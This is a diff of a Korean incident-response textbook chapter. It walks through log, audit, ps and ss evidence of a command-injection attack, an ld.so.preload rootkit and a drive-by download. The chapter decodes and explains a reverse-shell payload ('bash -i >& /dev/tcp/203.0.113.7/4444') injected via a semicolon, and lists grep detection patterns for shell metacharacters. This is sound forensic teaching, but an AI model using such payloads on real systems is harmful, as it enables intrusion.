@@ -141,7 +141,7 @@
 type=SYSCALL msg=audit(1796668862.517:4021): arch=c000003e syscall=59 success=yes exit=0 ... ppid=1822 pid=5090 auid=4294967295 uid=33 ... comm="sh" exe="/usr/bin/dash" key="web_exec"
 
 ③ 커널 로그 /var/log/kern.log (iptables LOG, 전통 syslog 형식)
-Dec  8 03:44:10 web01 kernel: [81234.567890] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=203.0.113.7 ... PROTO=TCP SPT=45122 DPT=4444 ... SYN URGP=0 UID=33 GID=33
+Dec  8 03:44:10 web01 kernel: [93075.567890] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=203.0.113.7 ... PROTO=TCP SPT=45122 DPT=4444 ... SYN URGP=0 UID=33 GID=33
 
 ④ 관제 시스템(SIEM)으로 내보낸 EDR 경보 (UTC)
 2026-12-07T19:05:12Z host=web01 rule="Shell with outbound network connection" process=bash pid=5104 dst=203.0.113.7:4444</code></pre>
@@ -244,7 +244,7 @@ $ date -u -d @1796668862 '+%F %T %z'
 
 <h3>상황</h3>
 
-<p>12월 8일 04:05 관제 시스템에 "외부로 연결된 셸 프로세스" 경보가 web01(10.0.0.15, Debian, Apache + PHP)에서 올라왔다. 담당자는 서버를 끄지 않고 신뢰할 수 있는 도구로 프로세스·연결을 수집한 뒤 아래 로그를 확보했다. 2절의 타임라인이 이 사고다.</p>
+<p>12월 8일 04:05 관제 시스템에 "외부로 연결된 셸 프로세스" 경보가 web01(10.0.0.15, Debian, Apache + PHP)에서 올라왔다. 담당자는 서버를 끄지 않고 04:15에 신뢰할 수 있는 도구로 프로세스·연결을 수집하고 로그 사본을 떴다. 이어 셸 프로세스를 종료한 뒤 로그 사본을 한 번 더 떴다. 아래 웹 접근 로그는 두 번째 사본이다. 2절의 타임라인이 이 사고다.</p>
 
 <figure class="fig">
 <svg viewBox="0 0 720 400" role="img" xmlns="http://www.w3.org/2000/svg"><title>명령 삽입에서 리버스 셸까지의 메시지 순서</title><defs><marker id="k18m4" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k18m5" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker><marker id="k18m6" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-dash" d="M0 0L10 5L0 10z"/></marker></defs>
@@ -291,7 +291,7 @@ $ date -u -d @1796668862 '+%F %T %z'
 <li><strong>3행</strong>: 핑 진단 페이지의 정상 사용. 응답 412바이트가 기준값이 된다.</li>
 <li><strong>4행</strong>: <code>%3B</code>는 세미콜론(;)이다. 셸에서 세미콜론은 명령 구분자이므로 서버가 <code>ping … 127.0.0.1;id</code>를 실행했다면 <code>id</code>도 실행된다. 응답이 412에서 466바이트로 54바이트 늘었다. <code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code>와 줄바꿈의 길이(53+1)와 같다. 명령 삽입이 성공한 근거다.</li>
 <li><strong>5행</strong>: 운영체제와 커널 버전을 확인한다(<code>%20</code>은 공백). 다음 단계(권한 상승 도구 선택)를 위한 정보 수집이다.</li>
-<li><strong>6행</strong>: URL 디코딩하면 <code>127.0.0.1;bash -c "bash -i &gt;&amp; /dev/tcp/203.0.113.7/4444 0&gt;&amp;1"</code>다. <code>/dev/tcp/주소/포트</code>는 디스크의 파일이 아니라 bash가 리디렉션 대상으로 해석해 TCP(Transmission Control Protocol) 연결을 여는 특수 경로다. <code>bash -i</code>는 대화형 셸, <code>&gt;&amp;</code>는 표준 출력과 오류를, <code>0&gt;&amp;1</code>은 표준 입력을 그 연결로 돌린다. 기본 셸이 dash인 Debian에서는 <code>sh</code>가 이 문법을 모르므로 <code>bash -c</code>로 감쌌다. 크기 칸의 <code>-</code>는 Combined 형식의 <code>%b</code>가 본문 0바이트를 찍는 방식이다(기록 누락이 아니다). 이 줄은 셸 세션이 끝난 뒤에야 파일에 쓰였다(2절 심화).</li>
+<li><strong>6행</strong>: URL 디코딩하면 <code>127.0.0.1;bash -c "bash -i &gt;&amp; /dev/tcp/203.0.113.7/4444 0&gt;&amp;1"</code>다. <code>/dev/tcp/주소/포트</code>는 디스크의 파일이 아니라 bash가 리디렉션 대상으로 해석해 TCP(Transmission Control Protocol) 연결을 여는 특수 경로다. <code>bash -i</code>는 대화형 셸, <code>&gt;&amp;</code>는 표준 출력과 오류를, <code>0&gt;&amp;1</code>은 표준 입력을 그 연결로 돌린다. 로그에 <code>bash -c</code>가 한 겹 더 보이는 것은 <code>/dev/tcp</code>가 bash 전용 기능이고 Debian의 <code>sh</code>는 dash이기 때문이다. 이 줄은 셸 세션이 끝난 뒤에야 파일에 쓰였다(2절 심화). 그래서 04:15의 첫 사본에는 5행까지만 있었고, 03:44:09의 요청은 감사 로그(증거 ③)와 프로세스 트리(증거 ②)로 먼저 확인했다. 6행은 셸 프로세스를 종료한 뒤의 두 번째 사본에서 나타났다. 크기 칸의 <code>-</code>는 Combined 형식의 <code>%b</code>가 본문 0바이트를 찍는 방식이다(기록 누락이 아니다). 셸이 끝나면 ping 출력이 응답으로 돌아가야 하지만, 공격자 쪽 클라이언트가 응답을 기다리지 않고 먼저 연결을 끊었다면 본문을 보내지 못해 이렇게 찍힐 수 있다.</li>
 </ul>
 
 <pre><code># grep -Ei '%3B|%7C|%26%26|%60|%24%28|/dev/tcp|%2Fdev%2Ftcp' /var/log/apache2/access.log* | awk '{print $1}' | sort | uniq -c
@@ -300,7 +300,7 @@ $ date -u -d @1796668862 '+%F %T %z'
 127.0.0.1;uname -a</code></pre>
 
 <ul>
-<li>1행: 셸 메타문자를 URL 인코딩(URL Encoding)한 값과 <code>/dev/tcp</code>를 찾는다. <code>%3B</code>는 세미콜론, <code>%7C</code>는 파이프, <code>%26%26</code>은 &amp;&amp;, <code>%60</code>은 백틱, <code>%24%28</code>은 달러 기호와 여는 괄호(명령 치환)다. 이것들을 대소문자 무시(-i)로 찾아 출발지 IP별로 센다. 순환된 옛 로그까지 보려고 <code>access.log*</code>를 쓴다(압축된 .gz는 <code>zgrep</code>).</li>
+<li>1행: 두 번째 사본에 대한 검색이다(첫 사본이었다면 6행이 없어 2건). 셸 메타문자를 URL 인코딩(URL Encoding)한 값과 <code>/dev/tcp</code>를 찾는다. <code>%3B</code>는 세미콜론, <code>%7C</code>는 파이프, <code>%26%26</code>은 &amp;&amp;, <code>%60</code>은 백틱, <code>%24%28</code>은 달러 기호와 여는 괄호(명령 치환)다. 이것들을 대소문자 무시(-i)로 찾아 출발지 IP별로 센다. 순환된 옛 로그까지 보려고 <code>access.log*</code>를 쓴다(압축된 .gz는 <code>zgrep</code>).</li>
 <li>2행: 사람이 읽을 수 있게 디코딩한다. 디코딩은 분석 환경에서 하고, 디코딩한 명령을 그대로 실행하지 않는다.</li>
 </ul>
 
@@ -308,15 +308,15 @@ $ date -u -d @1796668862 '+%F %T %z'
 
 <pre><code># ps -eo user,pid,ppid,etime,args --forest
 USER         PID    PPID     ELAPSED COMMAND
-root         640       1  1-02:12:05 /usr/sbin/cron -f
-root        5230     640       15:14  \_ /usr/sbin/CRON -f
-www-data    5231    5230       15:14      \_ /bin/sh -c /tmp/.x/upd &gt;/dev/null 2&gt;&amp;1
-www-data    5232    5231       15:14          \_ /tmp/.x/upd
-root         911       1  1-02:11:40 /usr/sbin/apache2 -k start
-www-data    1822     911    21:40:02  \_ /usr/sbin/apache2 -k start
-www-data    5101    1822       21:05  |   \_ sh -c ping -c 1 127.0.0.1;bash -c "bash -i &gt;&amp; /dev/tcp/203.0.113.7/4444 0&gt;&amp;1"
-www-data    5104    5101       21:05  |       \_ bash -i
-www-data    1823     911    21:40:02  \_ /usr/sbin/apache2 -k start
+root         640       1  1-02:22:05 /usr/sbin/cron -f
+root        5230     640       25:14  \_ /usr/sbin/CRON -f
+www-data    5231    5230       25:14      \_ /bin/sh -c /tmp/.x/upd &gt;/dev/null 2&gt;&amp;1
+www-data    5232    5231       25:14          \_ /tmp/.x/upd
+root         911       1  1-02:21:40 /usr/sbin/apache2 -k start
+www-data    1822     911    21:50:02  \_ /usr/sbin/apache2 -k start
+www-data    5101    1822       31:05  |   \_ sh -c ping -c 1 127.0.0.1;bash -c "bash -i &gt;&amp; /dev/tcp/203.0.113.7/4444 0&gt;&amp;1"
+www-data    5104    5101       31:05  |       \_ bash -i
+www-data    1823     911    21:50:02  \_ /usr/sbin/apache2 -k start
 # ss -tnp | grep -E 'pid=(5104|5232),'
 ESTAB 0      0      10.0.0.15:45122   203.0.113.7:4444  users:(("bash",pid=5104,fd=2),("bash",pid=5104,fd=1),("bash",pid=5104,fd=0))
 ESTAB 0      0      10.0.0.15:51880  198.51.100.9:443   users:(("upd",pid=5232,fd=3))</code></pre>
@@ -332,7 +332,7 @@ ESTAB 0      0      10.0.0.15:51880  198.51.100.9:443   users:(("upd",pid=5232,f
 <text x="170" y="226" class="t-c t-s">짧게 살았다 사라진다. 외부 연결 없음</text>
 <rect x="430" y="36" width="200" height="34" rx="6" class="bx-plain"/><text x="530" y="58" class="t-c">apache2 (www-data)</text>
 <rect x="430" y="100" width="200" height="34" rx="6" class="bx-cipher"/><text x="530" y="122" class="t-c">sh -c "ping …;bash -c …"</text>
-<rect x="430" y="164" width="200" height="34" rx="6" class="bx-cipher"/><text x="530" y="186" class="t-c t-b">bash -i (21분째)</text>
+<rect x="430" y="164" width="200" height="34" rx="6" class="bx-cipher"/><text x="530" y="186" class="t-c t-b">bash -i (31분째)</text>
 <path d="M530 70 L530 100" class="ln" marker-end="url(#k18m7)"/><path d="M530 134 L530 164" class="ln-bad" marker-end="url(#k18m8)"/>
 <rect x="430" y="232" width="200" height="56" rx="6" class="bx-note"/><text x="530" y="254" class="t-c t-sk">fd 0·1·2 → 같은 소켓</text><text x="530" y="276" class="t-c t-sk">→ 203.0.113.7:4444</text>
 <path d="M530 198 L530 232" class="ln-bad" marker-end="url(#k18m8)"/>
@@ -342,8 +342,8 @@ ESTAB 0      0      10.0.0.15:51880  198.51.100.9:443   users:(("upd",pid=5232,f
 </figure>
 
 <ul>
-<li><strong>ps 1~4행</strong>: cron이 www-data의 작업을 실행해 <code>/tmp/.x/upd</code>가 15분째 돌고 있다. Debian의 cron은 작업마다 <code>CRON -f</code> 자식을 만들고 그 밑에서 <code>sh -c</code>로 명령을 실행한다. 임시 디렉터리 안의 숨김 디렉터리(.x)에서 실행 파일이 도는 것 자체가 비정상이다.</li>
-<li><strong>ps 5~9행</strong>: Apache 작업 프로세스(1822) 밑의 <code>sh -c</code>가 디코딩한 6행 명령 그대로이고, 그 밑의 <code>bash -i</code>가 21분 5초째 살아 있다. 셸 구현과 명령 형태에 따라 중간에 <code>bash -c</code> 프로세스가 하나 더 보이기도 한다.</li>
+<li><strong>ps 1~4행</strong>: cron이 www-data의 작업을 실행해 <code>/tmp/.x/upd</code>가 25분째(03:50 시작) 돌고 있다. Debian의 cron은 작업마다 <code>CRON -f</code> 자식을 만들고 그 밑에서 <code>sh -c</code>로 명령을 실행한다. 임시 디렉터리 안의 숨김 디렉터리(.x)에서 실행 파일이 도는 것 자체가 비정상이다. 등록된 일정은 10분마다인데(그림 K18-5 ⑨) 03:50에 뜬 것 하나만 보인다. 04:00·04:10 실행분은 이미 떠 있는 자신을 확인하고 바로 끝나는 식의 중복 실행 방지 때문으로 짐작되며, syslog에 남는 cron의 실행 기록(<code>CRON[…]: (www-data) CMD …</code>)으로 실행 횟수를 확인한다.</li>
+<li><strong>ps 5~9행</strong>: Apache 작업 프로세스(1822) 밑의 <code>sh -c</code>가 디코딩한 6행 명령 그대로이고, 그 밑의 <code>bash -i</code>가 31분 5초째(03:44:09 시작) 살아 있다. 셸 구현과 명령 형태에 따라 중간에 <code>bash -c</code> 프로세스가 하나 더 보이기도 한다.</li>
 <li><strong>ss 1행</strong>: bash(5104)의 fd 0·1·2가 모두 203.0.113.7:4444 연결이다. 셸의 입출력이 원격지에 붙어 있다. 로컬 포트 45122는 운영체제가 고른 임시 포트(Ephemeral Port)이고, 원격 포트 4444가 공격자가 고른 고정값이다.</li>
 <li><strong>ss 2행</strong>: upd가 198.51.100.9:443에 붙어 있다. 내려받기 서버가 곧 C&amp;C 서버로도 쓰인다. 443번이라 겉보기에는 HTTP를 TLS(Transport Layer Security)로 감싼 HTTPS(HTTP over TLS) 통신과 구별되지 않는다.</li>
 </ul>
@@ -370,7 +370,7 @@ type=EXECVE msg=audit(…03:49:12.611:4090) : argc=2 a0=crontab a1=/tmp/.x/c</co
 <li><strong>1행(규칙)</strong>: <code>-a always,exit</code> 시스템 호출이 끝날 때 항상 기록, <code>-F arch=b64</code> 64비트 호출 번호표 사용, <code>-S execve</code> 프로그램 실행 호출, <code>-F euid=33</code> 유효 사용자가 www-data일 때만, <code>-k web_exec</code> 검색용 이름표. 이 명령은 재부팅하면 사라지므로 <code>/etc/audit/rules.d/</code>의 규칙 파일에 같은 줄을 넣어 고정한다.</li>
 <li><strong>PROCTITLE·EXECVE</strong>: 인자에 공백·따옴표·제어 문자가 들어 있으면 auditd는 문자열 대신 16진수로 기록한다. 위 a2는 <code>ping -c 1 127.0.0.1;id</code>의 16진수다. <code>ausearch -i</code>가 풀어서 보여 준다. 웹 로그 4행과 같은 초(03:41:02)다.</li>
 <li><strong>SYSCALL</strong>: <code>arch=c000003e</code>는 x86-64, 그 아키텍처에서 <code>syscall=59</code>가 execve다. <code>ppid=1822</code>는 ps에서 본 Apache 작업 프로세스다. <code>auid=4294967295</code>는 32비트 −1, 곧 "로그인 사용자 미지정"이다. 사람이 SSH(Secure Shell)로 로그인해 실행했다면 그 사람의 UID가 auid로 따라다닌다. 데몬이 띄운 프로세스라는 근거다.</li>
-<li><strong>-i 출력</strong>: 명령 삽입 시험 → 셸 연결 → 도구 반입 → 지속성 등록이 순서대로 보인다. 그림 K18-4의 감사 로그 사건이 여기서 나왔다. 날짜 부분의 표기는 로캘에 따라 다르므로 줄였다.</li>
+<li><strong>-i 출력</strong>: 명령 삽입 시험 → 셸 연결 → 도구 반입 → 지속성 등록이 순서대로 보인다. 그림 K18-4의 감사 로그 사건이 여기서 나왔다. 날짜 부분의 표기는 로캘에 따라 다르므로 줄였다. 첫 출력에서 SYSCALL의 <code>items=2</code>는 이 사건에 경로(PATH) 레코드 두 개가 딸려 있다는 뜻인데, 지면상 그 줄들은 뺐다.</li>
 </ul>
 
 <div class="deep"><strong>심화 — auid는 왜 바뀌지 않나</strong>
@@ -383,8 +383,8 @@ type=EXECVE msg=audit(…03:49:12.611:4090) : argc=2 a0=crontab a1=/tmp/.x/c</co
 -P OUTPUT ACCEPT
 -A OUTPUT -m owner --uid-owner 33 -m conntrack --ctstate NEW -j LOG --log-prefix "WEB-OUT " --log-uid
 # grep 'WEB-OUT' /var/log/kern.log
-Dec  8 03:44:10 web01 kernel: [81234.567890] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=203.0.113.7 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=40211 DF PROTO=TCP SPT=45122 DPT=4444 WINDOW=64240 RES=0x00 SYN URGP=0 UID=33 GID=33
-Dec  8 03:47:31 web01 kernel: [81435.102114] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=198.51.100.9 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=7716 DF PROTO=TCP SPT=40318 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0 UID=33 GID=33</code></pre>
+Dec  8 03:44:10 web01 kernel: [93075.567890] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=203.0.113.7 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=40211 DF PROTO=TCP SPT=45122 DPT=4444 WINDOW=64240 RES=0x00 SYN URGP=0 UID=33 GID=33
+Dec  8 03:47:31 web01 kernel: [93276.102114] WEB-OUT IN= OUT=eth0 SRC=10.0.0.15 DST=198.51.100.9 LEN=60 TOS=0x00 PREC=0x00 TTL=64 ID=7716 DF PROTO=TCP SPT=40318 DPT=80 WINDOW=64240 RES=0x00 SYN URGP=0 UID=33 GID=33</code></pre>
 
 <ul>
 <li><strong>규칙</strong>: 기본 정책이 ACCEPT라 웹 서버 계정의 새 연결을 기록만 하고 막지는 않는다(<code>-m owner --uid-owner 33</code>은 로컬 프로세스가 만든 패킷을 소유 UID로 고르는 조건으로 OUTPUT·POSTROUTING 체인에서만 쓸 수 있다. <code>--log-uid</code>는 로그 줄에 UID를 붙인다).</li>
@@ -525,7 +525,7 @@ IEX (New-</code></pre>
 
 <h3>상황</h3>
 
-<p>경계 방화벽 담당자가 web02(10.0.0.16)에서 198.51.100.50의 443번으로 5분마다 나가는 연결을 발견했다. 그런데 web02 관리자는 "<code>ss</code>로 보면 그런 연결이 없다"고 답했다.</p>
+<p>경계 방화벽 담당자가 web02(10.0.0.16)에서 198.51.100.50의 443번으로 5분마다 나가는 연결을 발견했다. 그런데 web02 관리자는 "<code>netstat</code>으로 보면 그런 연결이 없다"고 답했다.</p>
 
 <pre><code># 경계 방화벽 fw01의 로그 (전달 체인에 넣은 LOG 규칙)
 Dec  8 09:00:02 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.100.50 LEN=60 ... PROTO=TCP SPT=51834 DPT=443 ... SYN URGP=0
@@ -541,7 +541,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 
 <p>교차 관점 비교(Cross-View Comparison)는 같은 대상을 서로 다른 경로(시스템 명령, 신뢰할 수 있는 별도 도구, 시스템 밖의 관찰)로 조회해 결과가 어긋나는 곳에서 은닉을 찾아내는 기법이다. 담당자는 읽기 전용 매체에 담아 온 정적 컴파일 도구(<code>/mnt/ir/bin/busybox</code>)를 함께 썼다.</p>
 
-<pre><code> 1  # ss -tanp | grep -c 198.51.100.50
+<pre><code> 1  # netstat -tanp | grep -c 198.51.100.50
  2  0
  3  # /mnt/ir/bin/busybox netstat -tnp | grep 198.51.100.50
  4  tcp        0      0 10.0.0.16:52011         198.51.100.50:443       ESTABLISHED 2290/kdevtmpd
@@ -559,7 +559,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 16  0</code></pre>
 
 <ul>
-<li><strong>1~4행</strong>: 시스템의 <code>ss</code>는 0건, 정적 바이너리 busybox의 <code>netstat</code>은 그 연결과 PID 2290을 보여 준다. 같은 커널에 물었는데 답이 다르다. 차이는 "동적 링크 라이브러리를 거치느냐"뿐이다.</li>
+<li><strong>1~4행</strong>: 시스템의 <code>netstat</code>은 0건, 정적 바이너리 busybox의 <code>netstat</code>은 그 연결과 PID 2290을 보여 준다. 같은 커널에 물었는데 답이 다르다. 둘 다 <code>/proc/net/tcp</code>를 읽는다. 차이는 "동적 링크 라이브러리를 거치느냐"뿐이다.</li>
 <li><strong>5~8행</strong>: 시스템 <code>ps</code>는 머리글만 출력한다(그런 프로세스 없음). busybox는 root 소유의 <code>[kdevtmpd]</code>를 보여 준다. 대괄호 이름은 원래 커널 스레드의 표시인데, 사용자 프로그램도 자기 이름을 이렇게 바꿀 수 있다.</li>
 <li><strong>9~10행</strong>: 진짜 커널 스레드는 실행 파일이 없어 <code>/proc/PID/exe</code> 링크가 비어 있다. 이 프로세스는 라이브러리 디렉터리 안의 숨김 디렉터리(.cache)에 있는 파일을 실행 중이다. 커널 스레드로 위장한 사용자 프로세스다.</li>
 <li><strong>11~14행</strong>: 시스템 <code>cat</code>에는 파일이 "없다". busybox에는 있다. <code>/etc/ld.so.preload</code>에 적힌 라이브러리는 동적 링크되는 <strong>모든</strong> 프로그램에 먼저 올라가므로, 그 라이브러리가 파일 목록·연결 목록 조회 함수를 가로채 자기 흔적과 이 설정 파일까지 걸러 낸다.</li>
@@ -570,7 +570,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 <svg viewBox="0 0 720 290" role="img" xmlns="http://www.w3.org/2000/svg"><title>세 관점의 교차 비교 결과</title><defs></defs>
 <rect x="190" y="10" width="160" height="44" rx="6" class="bx-proc"/><text x="270" y="30" class="t-c t-b">외부 관찰</text><text x="270" y="47" class="t-c t-s">경계 방화벽 로그</text>
 <rect x="370" y="10" width="160" height="44" rx="6" class="bx-proc"/><text x="450" y="30" class="t-c t-b">정적 도구</text><text x="450" y="47" class="t-c t-s">busybox(외부 매체)</text>
-<rect x="550" y="10" width="160" height="44" rx="6" class="bx-cipher"/><text x="630" y="30" class="t-c t-b">시스템 도구</text><text x="630" y="47" class="t-c t-s">ss · ps · cat</text>
+<rect x="550" y="10" width="160" height="44" rx="6" class="bx-cipher"/><text x="630" y="30" class="t-c t-b">시스템 도구</text><text x="630" y="47" class="t-c t-s">netstat · ps · cat</text>
 <rect x="10" y="66" width="170" height="40" rx="6" class="bx"/><text x="95" y="91" class="t-c t-sk">198.51.100.50:443 연결</text>
 <rect x="10" y="114" width="170" height="40" rx="6" class="bx"/><text x="95" y="139" class="t-c t-sk">PID 2290 프로세스</text>
 <rect x="10" y="162" width="170" height="40" rx="6" class="bx"/><text x="95" y="187" class="t-c t-sk">/etc/ld.so.preload</text>
@@ -591,7 +591,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 
 <h3>커널 모듈형이 의심될 때: 오염 표시 읽기</h3>
 
-<p>다른 서버 db02에서는 정적 도구로도 연결이 보이지 않았다. 이때 볼 수 있는 단서 하나가 커널 오염(taint) 표시다. 리눅스 커널은 서명되지 않았거나 커널 소스 트리 밖에서 빌드된 모듈이 올라오면 그 사실을 비트로 기록하고, 이 값은 모듈을 내려도 재부팅 전까지 지워지지 않는다.</p>
+<p>다른 서버 db02에서는 정적 도구로도 연결이 보이지 않았다. 이때 볼 수 있는 단서 하나가 커널 오염(taint) 표시다. 리눅스 커널은 서명 검증을 통과하지 못했거나 커널 소스 트리 밖에서 빌드된 모듈이 올라오면 그 사실을 비트로 기록하고, 이 값은 모듈을 내려도 재부팅 전까지 지워지지 않는다.</p>
 
 <pre><code># /mnt/ir/bin/busybox cat /proc/sys/kernel/tainted
 12288
@@ -623,7 +623,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 <li><strong>tainted 12288</strong>: 커널 소스 밖에서 빌드된 모듈(O)과 서명 검증을 통과하지 못한 모듈(E)이 올라온 적이 있다.</li>
 <li><strong>dmesg</strong>: 그 모듈의 이름(ipt_monitor, 이 예의 가상 이름)과 시각이 남았다. 대괄호 안 숫자는 부팅 후 경과 초다. <code>uptime -s</code>의 부팅 시각(12-06 22:41:17)에 5012초(약 1시간 23분 32초)를 더하면 12월 7일 00:04:49 무렵 적재됐다. 이 시각 전후의 인증 로그·감사 로그가 침입 경로를 가리킨다.</li>
 <li><strong>/proc/modules에 0건</strong>: 적재 기록은 있는데 현재 목록에는 없다. 내려갔거나 <strong>목록에서 자신을 숨겼다</strong>. LKM(Loadable Kernel Module), 곧 적재형 커널 모듈로 된 루트킷의 대표적 정황이다.</li>
-<li>판단 주의: VirtualBox 게스트 도구나 일부 제조사 드라이버처럼 정상 모듈도 O·E를 켠다. 자산 대장과 기준선(Baseline)의 모듈 목록과 비교해 "설명되지 않는 모듈"인지 본다.</li>
+<li>판단 주의: VirtualBox 게스트 도구나 일부 제조사 드라이버처럼 정상 모듈도 O·E를 켠다. 자산 대장과 기준선(Baseline)의 모듈 목록과 비교해 "설명되지 않는 모듈"인지 본다. 또 E 비트는 모듈 서명 검증을 켜 두되 강제하지는 않는 커널에서만 남는다. 서명을 강제하는 커널(예: Secure Boot와 함께 잠금 모드로 동작하는 경우)이라면 서명 없는 모듈은 적재 자체가 거부된다. 반대로 root를 쥔 공격자는 커널 메모리의 오염 값을 되돌릴 수도 있으므로, web02처럼 0이 나와도 깨끗하다는 증명은 아니다.</li>
 </ul>
 
 <h3>판단에서 대응으로</h3>
@@ -650,7 +650,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 <table>
 <thead><tr><th>질문</th><th>모범 판단</th></tr></thead>
 <tbody>
-<tr><td>루트킷을 의심한 근거</td><td>외부 방화벽에 보이는 연결이 서버의 <code>ss</code>에는 없고, 정적 도구에는 보인다. 시스템 <code>cat</code>으로는 <code>/etc/ld.so.preload</code>가 없는데 정적 도구로는 있다</td></tr>
+<tr><td>루트킷을 의심한 근거</td><td>외부 방화벽에 보이는 연결이 서버의 <code>netstat</code>에는 없고, 정적 도구에는 보인다. 시스템 <code>cat</code>으로는 <code>/etc/ld.so.preload</code>가 없는데 정적 도구로는 있다</td></tr>
 <tr><td>은닉 층</td><td>동적 라이브러리 선적재(사용자 모드). 커널 오염 표시 0, 정적 도구가 정상 동작</td></tr>
 <tr><td>공격자 권한</td><td>root. <code>/etc/ld.so.preload</code>와 시스템 라이브러리 디렉터리는 root만 쓸 수 있고, 숨은 프로세스가 root로 돈다</td></tr>
 <tr><td>대응</td><td>메모리·디스크 증거 확보 → 외부 로그로 침입 경로 분석 → 깨끗한 매체로 재설치 → 원인 패치 → 서버에 있던 모든 비밀값(계정 암호, SSH 키, 인증서 개인키[Private Key], DB 접속 정보) 교체 → 같은 지표(198.51.100.50, 파일 해시·경로)로 다른 서버 검색</td></tr>
@@ -698,11 +698,11 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 <table>
 <thead><tr><th class="c">열</th><th>예</th><th>뜻</th></tr></thead>
 <tbody>
-<tr><td class="c">1</td><td><code>1796692320.114</code></td><td>기록 시각. 유닉스 시각(초.밀리초). 1796692320은 2026-12-08 10:12:00 KST. 몇 초 안의 순서를 따질 때는 2열의 처리 시간도 함께 본다</td></tr>
+<tr><td class="c">1</td><td><code>1796692320.114</code></td><td>기록 시각. 요청 처리가 끝나 로그에 쓰인 시각이고, 요청이 시작된 시각은 1열에서 2열(밀리초)을 뺀 값이다. 유닉스 시각(초.밀리초). 1796692320은 2026-12-08 10:12:00 KST. 몇 초 안의 순서를 따질 때는 2열의 처리 시간도 함께 본다</td></tr>
 <tr><td class="c">2</td><td><code>182</code></td><td>처리에 걸린 시간(밀리초)</td></tr>
 <tr><td class="c">3</td><td><code>10.10.5.23</code></td><td>클라이언트 IP</td></tr>
 <tr><td class="c">4</td><td><code>TCP_MISS/200</code></td><td>캐시 결과/HTTP 상태 코드(Status Code). MISS는 캐시에 없어 원 서버에서 가져왔다는 뜻</td></tr>
-<tr><td class="c">5</td><td><code>48211</code></td><td>클라이언트에 보낸 바이트 수</td></tr>
+<tr><td class="c">5</td><td><code>48211</code></td><td>클라이언트에 보낸 바이트 수(응답 헤더 포함. 파일 크기보다 헤더만큼 크다)</td></tr>
 <tr><td class="c">6~7</td><td><code>GET http://…</code></td><td>메서드와 URL</td></tr>
 <tr><td class="c">8</td><td><code>-</code></td><td>인증된 사용자 이름(없으면 -)</td></tr>
 <tr><td class="c">9</td><td><code>HIER_DIRECT/203.0.113.10</code></td><td>어떻게 가져왔나/실제 접속한 서버 IP</td></tr>
@@ -716,7 +716,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 <li><strong>2행</strong>: 0.4초 뒤 사용자가 들어간 적 없는 다른 도메인의 카운터 주소로 요청이 가고 302(다른 곳으로 이동) 응답을 받았다. 1행 페이지에 숨겨진 코드가 브라우저를 넘긴 것이다. 중간 리다이렉트를 두면 유포지 주소가 경유지 소스에 드러나지 않는다.</li>
 <li><strong>3행</strong>: 302가 가리킨 곳, 도메인 없이 IP로 된 서버의 랜딩 페이지(Landing Page). 익스플로잇 킷이 브라우저·플러그인 버전을 확인하는 단계다.</li>
 <li><strong>4행</strong>: 1.2초 뒤 이진 데이터(<code>application/octet-stream</code>)를 받는다. 확인된 환경에 맞춘 취약점 공격 코드로 추정한다.</li>
-<li><strong>5행</strong>: 이름은 <code>.jpg</code>인데 Content-Type이 윈도우 실행 파일(<code>application/x-msdownload</code>), 크기 240KB다. 확장자 위장이다. 1행부터 3.1초 만에 5단계가 끝났다. 사람이 클릭할 시간이 아니다.</li>
+<li><strong>5행</strong>: 이름은 <code>.jpg</code>인데 Content-Type이 윈도우 실행 파일(<code>application/x-msdownload</code>), 크기 240KB다. 확장자 위장이다. 1행부터 약 3초 만에 5단계가 끝났다. 사람이 클릭할 시간이 아니다.</li>
 <li><strong>6~7행</strong>: 약 1분 간격으로 또 다른 도메인(실제 접속 IP 198.51.100.23)의 <code>gate.php</code>에 POST하고 64바이트를 받는다. 감염된 악성코드가 C&amp;C 서버에 보고하고 지시를 받는 비콘이다.</li>
 </ul>
 
@@ -732,7 +732,7 @@ Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.1
 <path d="M130 165 L208 190" class="ln-bad" marker-end="url(#k18m15)"/>
 <path d="M130 180 L208 284" class="ln-bad-dash" marker-end="url(#k18m15)"/>
 <rect x="450" y="10" width="260" height="300" rx="8" class="bx"/>
-<text x="580" y="34" class="t-c t-b">시각(10:12:00 기준)</text>
+<text x="580" y="34" class="t-c t-b">1행 기록 시각 기준(초)</text>
 <text x="470" y="64" class="t-m">+0.000</text><text x="560" y="64" class="t-sk">① 뉴스 페이지</text>
